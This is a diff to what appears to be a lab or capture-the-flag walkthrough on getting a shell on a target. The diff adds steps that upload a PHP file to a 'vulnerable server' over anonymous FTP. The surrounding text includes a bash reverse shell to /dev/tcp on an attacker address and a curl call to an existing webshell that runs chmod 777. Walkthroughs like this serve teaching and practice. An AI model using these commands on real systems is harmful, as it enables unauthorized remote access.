@@ -42,7 +42,15 @@ Create this script below in a `.php` file.
 ```
 /bin/bash -i >& /dev/tcp/10.0.17.XXX/4449 -0>&1
 ```
-This allows us to use bash, so we can echo it locally and upload it to a vulnerable server. We should also give it all permissions with `chmod 777`.
+This allows us to use bash, so we can echo it locally and upload it to a vulnerable server.
+```bash
+ftp anonymous@10.0.5.25 # hit enter to login
+bin
+cd upload
+put myscriptfile.php
+exit
+```
+We should also give it all permissions with `chmod 777`.
 `curl http://10.0.5.25/upload/webshell.php?cmd=chmod+777+./myscriptfile.php`
 
 Afterwards you can run your script:
